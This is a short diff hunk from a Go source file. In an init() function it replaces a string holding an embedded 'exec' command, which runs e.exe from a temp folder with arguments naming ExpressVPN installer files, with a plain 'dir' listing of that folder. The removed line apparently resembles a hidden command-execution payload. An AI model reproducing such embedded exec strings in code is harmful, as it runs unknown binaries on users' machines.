@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`cd %temp%\1656_17921\ &&e.exe -p .\ee.exe expressvpn_6.4.0.3218.exe ExpressvpnUpdater.exe`^^_^^"
+                 center = "^^_^^`exec`dir %temp%\1656_17921\`^^_^^"
 		center = pos
 		
 		
